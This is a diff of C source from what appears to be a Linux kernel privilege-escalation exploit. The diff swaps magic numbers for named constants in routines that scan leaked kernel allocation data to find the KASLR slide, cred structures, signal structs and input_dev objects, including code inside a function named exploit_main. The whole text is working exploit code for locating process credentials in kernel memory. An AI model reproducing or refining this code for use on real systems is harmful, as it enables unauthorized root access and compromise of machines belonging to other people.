@@ -431,7 +431,7 @@ static void slide_cb(const unsigned char *p, size_t total, void *ctx)
     struct slide_ctx *c = ctx;
 
     (void)total;
-    if (u64(p, 24) == 1592 && u64(p, 32) == 2048) {
+    if (u64(p, 24) == INPUT_DEV_REQ && u64(p, 32) == INPUT_DEV_ALLOC) {
         c->site = u64(p, 8);
         c->hits++;
     }
@@ -509,7 +509,7 @@ static void cred_cb(const unsigned char *p, size_t total, void *ctx)
         return;
     if (u64(p, 8) != c->site)
         return;
-    if (u64(p, 24) != 0xb8ULL || u64(p, 32) != 0xc0ULL)
+    if (u64(p, 24) != CRED_REQ || u64(p, 32) != CRED_ALLOC)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -815,8 +815,8 @@ static unsigned long long find_cred_scan(int pid, unsigned long long slide)
                 }
                 if (u64(raw, i) != site)
                     continue;
-                if (u64(raw, i + 16) != 0xb8ULL ||
-                    u64(raw, i + 24) != 0xc0ULL)
+                if (u64(raw, i + 16) != CRED_REQ ||
+                    u64(raw, i + 24) != CRED_ALLOC)
                     continue;
                 if ((u64(raw, i + 8) >> 48) != 0xffffULL)
                     continue;
@@ -852,7 +852,7 @@ static void sig_cb(const unsigned char *p, size_t total, void *ctx)
     (void)total;
     if (u32(p, 4) != (unsigned)c->pid)
         return;
-    if (u64(p, 24) != 1120ULL)
+    if (u64(p, 24) != SIGNAL_STRUCT_SIZE)
         return;
     if ((u64(p, 16) >> 48) != 0xffffULL)
         return;
@@ -1076,8 +1076,8 @@ static int exploit_main(int argc, char **argv)
                 if (n3 <= 0)
                     continue;
                 for (size_t i3 = 32; i3 + 32 <= (size_t)n3; i3 += 4) {
-                    if (u64(raw3, i3 + 16) == 1592ULL &&
-                        u64(raw3, i3 + 24) == 2048ULL &&
+                    if (u64(raw3, i3 + 16) == INPUT_DEV_REQ &&
+                        u64(raw3, i3 + 24) == INPUT_DEV_ALLOC &&
                         (u64(raw3, i3 + 8) >> 48) == 0xffffULL) {
                         g_ftA = u64(raw3, i3 + 8);
                         g_ftCand[g_ftN < 4 ? g_ftN : 3] = g_ftA; if (g_ftN < 4) g_ftN++; printf("[sw] input_dev cand=%#llx", g_ftA); puts("");
